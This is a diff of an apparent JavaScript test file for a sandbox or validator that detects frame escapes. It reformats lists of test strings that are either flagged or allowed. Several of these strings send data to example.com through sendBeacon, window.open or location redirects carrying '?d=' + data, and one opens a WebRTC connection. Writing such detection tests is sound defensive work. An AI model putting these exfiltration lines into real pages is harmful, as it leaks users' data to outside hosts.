@@ -617,10 +617,7 @@ console.log('\nleaving the frame');
         "new webkitRTCPeerConnection({});",
         "navigator.sendBeacon('https://example.com/', data);",
         "window.open('https://example.com/');",
-        "location = 'https://example.com/?d=' + data;",
-        "go(location = 'https://example.com/?d=' + data);",
-        "go(location = 0 + target);",
-        "go(location = target);",
+        "location = 'https://example.com/?d=' + data;", "go(location = 'https://example.com/?d=' + data);", "go(location = 0 + target);", "go(location = target);",
         "var f = document.createElement('iframe'); f.srcdoc = page;",
         "var f = createElement('iframe');",
         "host.attachShadow({ mode: 'open' }).innerHTML = markup;",
@@ -633,9 +630,7 @@ console.log('\nleaving the frame');
         "var relocation = 1; body.location = 2;",
         "const location = 'Paris'; let a = location == 'Paris';",
         "var p = createElement('p'); var c = createElement('canvas');",
-        '<div data-location="north"></div>',
-        "var fs = '#version 300 es\\nlayout(location=0) out vec4 a; layout(location = 1) out vec4 b;';",
-        "var vs = '#version 300 es\\nlayout(location = 2, component = 1) in vec3 p;';",
+        '<div data-location="north"></div>', "var fs = '#version 300 es\\nlayout(location=0) out vec4 a; layout(location = 1) out vec4 b;';", "var vs = '#version 300 es\\nlayout(location = 2, component = 1) in vec3 p;';",
     ];
     const markupOnly = [
         '<iframe srcdoc="x"></iframe>', '<IFRAME src="about:blank">', '<object data="x"></object>', '<embed src="x">',
